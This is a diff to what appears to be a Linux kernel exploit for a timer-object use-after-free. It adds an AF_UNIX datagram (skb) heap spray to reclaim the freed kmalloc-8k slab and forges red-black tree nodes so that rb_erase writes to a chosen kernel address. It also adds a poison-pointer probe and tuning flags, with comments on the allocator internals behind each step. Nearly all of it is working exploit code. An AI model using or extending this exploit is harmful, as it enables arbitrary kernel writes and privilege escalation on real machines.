@@ -95,6 +95,7 @@
 #include <sys/mman.h>
 #include <sys/prctl.h>
 #include <sys/resource.h>
+#include <sys/socket.h>
 #include <sys/syscall.h>
 #include <sys/time.h>
 #include <sys/types.h>
@@ -570,14 +571,48 @@ static void churn_timers(int n)
  * correct for any of the 29 slots and for either 4 KiB half of the slab
  * (SLAB_FREELIST_RANDOM makes slot choice unpredictable; see
  * work/timer-98260/payload_model.py for the exhaustive replay). */
+static uint64_t g_poison;   /* non-zero: fill everything except the grid with it */
+
+static void put64(unsigned char *buf, size_t len, size_t off, uint64_t v)
+{
+    if (off + 8 <= len)
+        memcpy(buf + off, &v, 8);
+}
+
+/* The fake node needs exactly three qwords at slab-relative offset
+ *   node + 0x00 = 0   (pc: red, parent NULL -> no WARN_ON_ONCE, rb_next() = NULL)
+ *   node + 0x08 = 0   (rb_right: selects the "child is rb_left" erase arm)
+ *   node + 0x10 = T   (rb_left: rb_erase performs *(u64 *)T = pc)
+ * and we emit the grid for all 29 slots, so neither SLAB_FREELIST_RANDOM nor the
+ * two 4 KiB halves of the slab matter.  When the buffer is shorter than the
+ * 8 KiB slab (4 KiB anon page, 7872-byte skb data area) the slot position is
+ * also emitted modulo the buffer length so either half is covered. */
 static void build_payload(unsigned char *buf, size_t len, uint64_t target)
 {
-    memset(buf, 0, len);
+    if (g_poison) {
+        /* Decisive probe: everything outside the grid carries a non-canonical
+         * pointer.  If the stale node lands on the grid we get the clean NULL
+         * write; if it lands anywhere else the erase dereferences the poison and
+         * faults, proving the page was ours.  No fault at all => the spray never
+         * reclaimed the slab page. */
+        for (size_t o = 0; o + 8 <= len; o += 8)
+            memcpy(buf + o, &g_poison, 8);
+    } else {
+        memset(buf, 0, len);
+    }
     for (int k = 0; k < TIMER_OBJS_PER_SLAB; k++) {
         size_t node = TIMER_NODE_OFF + (size_t)k * TIMER_STRIDE;
-        size_t q = (node + 0x10) & (PAGE - 1);      /* rb_left within the 4K page */
-        if (q + 8 <= len)
-            memcpy(buf + q, &target, 8);
+        size_t offs[2];
+        int n = 0;
+
+        offs[n++] = node;
+        if ((node & (PAGE - 1)) != node)
+            offs[n++] = node & (PAGE - 1);
+        for (int i = 0; i < n; i++) {
+            put64(buf, len, offs[i] + 0x00, 0);
+            put64(buf, len, offs[i] + 0x08, 0);
+            put64(buf, len, offs[i] + 0x10, target);
+        }
     }
 }
 
@@ -608,6 +643,78 @@ static int spray_pages(uint64_t target, int npages)
     }
     free(payload);
     return g_spray_n;
+}
+
+/* ------------------------------------------------------------------------
+ * skb spray: the reclaim medium that actually matches the freed slab.
+ *
+ * An order-1 slab handed back by SLUB lands on the buddy allocator's *order-1*
+ * free list, and __rmqueue() only walks up from the requested order.  A 4 KiB
+ * anonymous fault (order 0) therefore never touches it while any order-0 page
+ * exists -- which is why the anon-page spray could not work.
+ *
+ * A queued AF_UNIX SOCK_DGRAM datagram is different: __alloc_skb() does
+ * kmalloc_reserve(len + SKB_DATA_ALIGN(sizeof(skb_shared_info))), so a ~7900
+ * byte datagram allocates from the kmalloc-8k cache, whose slabs are order-1
+ * with exactly one object each (new_slab() -> alloc_pages(order 1), LIFO off the
+ * buddy free list).  The user data is copied at offset 0 of that object, and the
+ * object stays allocated while the datagram is queued and never received.
+ *
+ * Data capacity per object is 8192 - 0x140ish, so a few slot positions past
+ * ~0x1EC0 cannot be written; those stay zero from the skb_shared_info area and
+ * are harmless (rb_left == 0 -> parent NULL -> no deref).
+ * ---------------------------------------------------------------------- */
+#define SKB_LEN 7872
+#define SKB_MAX_FDS 2048
+
+static int g_skb_fds[SKB_MAX_FDS];
+static int g_skb_nfds;
+static int g_skb_sent;
+
+static int skb_spray(uint64_t target, int nsock, int per)
+{
+    unsigned char *pl = malloc(8192);
+    size_t alloc = 0;
+    int sent = 0;
+
+    if (!pl)
+        return 0;
+    build_payload(pl, SKB_LEN, target);   /* positions past SKB_LEN stay zero */
+
+    for (int i = 0; i < nsock; i++) {
+        int sv[2];
+        int snd = 1 << 20;
+        if (socketpair(AF_UNIX, SOCK_DGRAM, 0, sv) != 0)
+            break;
+        setsockopt(sv[0], SOL_SOCKET, SO_SNDBUF, &snd, sizeof(snd));
+        if (g_skb_nfds + 2 > SKB_MAX_FDS) {
+            close(sv[0]);
+            close(sv[1]);
+            break;
+        }
+        g_skb_fds[g_skb_nfds++] = sv[0];
+        g_skb_fds[g_skb_nfds++] = sv[1];
+        for (int k = 0; k < per; k++) {
+            ssize_t r = send(sv[0], pl, SKB_LEN, MSG_DONTWAIT | MSG_NOSIGNAL);
+            if (r != SKB_LEN)
+                break;               /* send buffer full */
+            sent++;
+            alloc += 8192;
+        }
+    }
+    g_skb_sent += sent;
+    free(pl);
+    logf_("  skb spray: +%d queued objects (%.1f MiB), %d sockets, total %d\n",
+          sent, (double)alloc / (1024.0 * 1024.0), g_skb_nfds / 2, g_skb_sent);
+    return sent;
+}
+
+static void skb_release(void)
+{
+    for (int i = 0; i < g_skb_nfds; i++)
+        close(g_skb_fds[i]);
+    g_skb_nfds = 0;
+    g_skb_sent = 0;
 }
 
 static void free_spray(void)
@@ -644,6 +751,9 @@ struct round_cfg {
     int refill;        /* objects in the deactivation burst */
     int stages;        /* spray stages (interleaved with stage_ms sleeps) */
     int stage_ms;
+    int skb_socks;     /* AF_UNIX socketpairs per stage */
+    int skb_per;       /* datagrams per socket */
+    int skb_only;      /* skip the (ineffective) anon-page spray */
 };
 
 /* returns 1 = write performed, 0 = trigger missed (retryable), -1 = fatal */
@@ -808,11 +918,15 @@ static int run_round(const struct round_cfg *cfg, int idx)
     if (per < 1)
         per = 1;
     for (int stage = 0; stage < cfg->stages; stage++) {
-        n = spray_pages(cfg->target, per);
+        skb_spray(cfg->target, cfg->skb_socks, cfg->skb_per);
+        if (!cfg->skb_only)
+            n = spray_pages(cfg->target, per);
         usleep((useconds_t)cfg->stage_ms * 1000);
     }
     usleep((useconds_t)cfg->rcu_wait_ms * 1000);
-    n = spray_pages(cfg->target, per);
+    skb_spray(cfg->target, cfg->skb_socks, cfg->skb_per);
+    if (!cfg->skb_only)
+        n = spray_pages(cfg->target, per);
     logf_("round%d: sprayed %d pages total\n", idx, n);
     if (g_verbose)
         dump_slab("after-spray");
@@ -862,6 +976,9 @@ int main(int argc, char **argv)
     cfg.refill = 3 * TIMER_OBJS_PER_SLAB;
     cfg.stages = 30;
     cfg.stage_ms = 20;
+    cfg.skb_socks = 8;
+    cfg.skb_per = 40;
+    cfg.skb_only = 0;
 
     if (argc > 1 && strcmp(argv[1], "--execed") == 0)
         _exit(0);
@@ -889,6 +1006,14 @@ int main(int argc, char **argv)
             cfg.stages = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--stage-ms") && i + 1 < argc)
             cfg.stage_ms = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--skb-socks") && i + 1 < argc)
+            cfg.skb_socks = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--skb-per") && i + 1 < argc)
+            cfg.skb_per = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--skb-only"))
+            cfg.skb_only = 1;
+        else if (!strcmp(argv[i], "--poison"))
+            g_poison = 0xdead000000001000ULL;
         else if (!strcmp(argv[i], "--gdelay") && i + 1 < argc)
             g_kill_delay_us = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--vmavec") && i + 1 < argc)
